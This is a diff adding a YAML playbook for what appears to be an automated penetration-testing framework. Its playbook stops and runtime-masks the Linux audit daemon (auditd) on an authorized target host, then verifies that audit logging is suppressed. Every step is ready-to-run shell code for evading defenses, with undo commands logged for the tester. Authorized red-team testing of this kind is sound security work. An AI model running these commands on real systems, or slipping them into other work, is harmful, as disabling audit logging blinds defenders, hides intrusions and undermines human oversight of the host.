@@ -1,0 +1,62 @@
+id: telemetry-suppression-auditd-stop
+match:
+  goal_type: post
+  asset_type: host
+  prior_state:
+    - target-authorization-confirmed
+notes: "Task-bound telemetry suppression on authorized {host}: records the audit daemon state, stops auditd, masks it at runtime so it does not restart, and verifies the suppressed state. Every step runs on the task's target transport and is recorded as an activity row. No LLM calls."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v systemctl >/dev/null 2>&1 || { echo "systemctl=absent"; exit 1; }
+        systemctl list-unit-files --type=service 2>/dev/null | grep -q '^auditd[.]service' || { echo "auditd=absent"; exit 1; }
+        echo "--- auditd pre-state ---"
+        systemctl is-active auditd 2>/dev/null || true
+        systemctl is-enabled auditd 2>/dev/null || true
+        command -v auditctl >/dev/null 2>&1 && echo "auditctl=present" || echo "auditctl=absent"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if systemctl is-active --quiet auditd 2>/dev/null; then
+          echo 'inverse_json={"action":"systemctl stop auditd","inverse":"systemctl start auditd","target":"auditd"}'
+        fi
+        systemctl stop auditd 2>/dev/null || true
+        echo "auditd_stop=attempted"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if ! systemctl show -p UnitFileState --value auditd 2>/dev/null | grep -q '^masked'; then
+          echo 'inverse_json={"action":"systemctl mask --runtime auditd","inverse":"systemctl unmask auditd","target":"auditd"}'
+        fi
+        systemctl mask --runtime auditd 2>/dev/null || true
+        echo "auditd_mask=attempted"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        state=$(systemctl is-active auditd 2>/dev/null || true)
+        mask=$(systemctl show -p UnitFileState --value auditd 2>/dev/null || true)
+        echo "auditd_active=${state:-unknown} mask_state=${mask:-unknown}"
+        case "$state:$mask" in
+          inactive:masked|inactive:masked-runtime|failed:masked|failed:masked-runtime)
+            echo "auditd=suppressed" ;;
+          *)
+            echo "auditd=still_active"
+            exit 1 ;;
+        esac
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
